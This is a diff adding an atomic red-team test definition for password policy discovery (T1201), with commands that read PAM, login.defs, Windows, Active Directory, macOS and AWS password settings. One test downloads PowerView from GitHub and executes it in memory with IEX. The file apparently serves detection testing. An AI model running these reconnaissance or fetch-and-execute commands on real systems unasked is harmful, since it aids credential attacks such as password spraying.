@@ -1,0 +1,79 @@
+{
+  "ID": "T1201",
+  "Title": "Password Policy Discovery",
+  "Description": "Adversaries enumerate the password complexity, expiration, and account policies configured on local systems, domains, and cloud accounts to inform credential-based attack strategies such as password spraying.",
+  "atomic_tests": [
+    {
+      "title": "Examine password complexity policy - Ubuntu",
+      "auto_generated_guid": "085fe567-ac84-47c7-ac4c-2688ce28265b",
+      "description": "Displays the PAM password complexity configuration on Ubuntu Linux.",
+      "command": "cat /etc/pam.d/common-password\n"
+    },
+    {
+      "title": "Examine password complexity policy - FreeBSD",
+      "auto_generated_guid": "a7893624-a3d7-4aed-9676-80498f31820f",
+      "description": "Displays the PAM password complexity configuration on FreeBSD.",
+      "command": "cat /etc/pam.d/passwd\n"
+    },
+    {
+      "title": "Examine password complexity policy - CentOS/RHEL 7.x",
+      "auto_generated_guid": "78a12e65-efff-4617-bc01-88f17d71315d",
+      "description": "Displays the pwquality password complexity configuration on CentOS/RHEL 7.x.",
+      "command": "cat /etc/security/pwquality.conf\n"
+    },
+    {
+      "title": "Examine password complexity policy - CentOS/RHEL 6.x",
+      "auto_generated_guid": "6ce12552-0adb-4f56-89ff-95ce268f6358",
+      "description": "Displays the PAM system-auth and pwquality password complexity configuration on CentOS/RHEL 6.x.",
+      "command": "cat /etc/pam.d/system-auth\ncat /etc/security/pwquality.conf\n"
+    },
+    {
+      "title": "Examine password expiration policy - All Linux",
+      "auto_generated_guid": "7c86c55c-70fa-4a05-83c9-3aa19b145d1a",
+      "description": "Displays the login.defs file containing password expiration policy settings.",
+      "command": "cat /etc/login.defs\n"
+    },
+    {
+      "title": "Examine local password policy - Windows",
+      "auto_generated_guid": "4588d243-f24e-4549-b2e3-e627acc089f6",
+      "description": "Uses net accounts to display the local Windows password policy.",
+      "command": "net accounts\n"
+    },
+    {
+      "title": "Examine domain password policy - Windows",
+      "auto_generated_guid": "46c2c362-2679-4ef5-aec9-0e958e135be4",
+      "description": "Uses net accounts /domain to display the domain password policy.",
+      "command": "net accounts /domain\n"
+    },
+    {
+      "title": "Examine password policy - macOS",
+      "auto_generated_guid": "4b7fa042-9482-45e1-b348-4b756b2a0742",
+      "description": "Uses pwpolicy to display account password policies on macOS.",
+      "command": "pwpolicy getaccountpolicies"
+    },
+    {
+      "title": "Get-DomainPolicy with PowerView",
+      "auto_generated_guid": "3177f4da-3d4b-4592-8bdc-aa23d0b2e843",
+      "description": "Downloads and loads PowerView, then runs Get-DomainPolicy to retrieve the domain or domain controller password policy.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1' -UseBasicParsing); Get-DomainPolicy -verbose\n"
+    },
+    {
+      "title": "Enumerate Active Directory Password Policy with get-addefaultdomainpasswordpolicy",
+      "auto_generated_guid": "b2698b33-984c-4a1c-93bb-e4ba72a0babb",
+      "description": "Uses the get-addefaultdomainpasswordpolicy cmdlet to enumerate the Active Directory domain password policy.",
+      "command": "get-addefaultdomainpasswordpolicy\n"
+    },
+    {
+      "title": "Use of SecEdit.exe to export the local security policy (including the password policy)",
+      "auto_generated_guid": "510cc97f-56ac-4cd3-a198-d3218c23d889",
+      "description": "Uses secedit.exe to export the local security policy, including the password policy, to a file.",
+      "command": "secedit.exe /export /areas SECURITYPOLICY /cfg output_mysecpol.txt\n"
+    },
+    {
+      "title": "Examine AWS Password Policy",
+      "auto_generated_guid": "15330820-d405-450b-bd08-16b5be5be9f4",
+      "description": "Uses the AWS CLI to retrieve the IAM account password policy.",
+      "command": " aws iam get-account-password-policy\n"
+    }
+  ]
+}
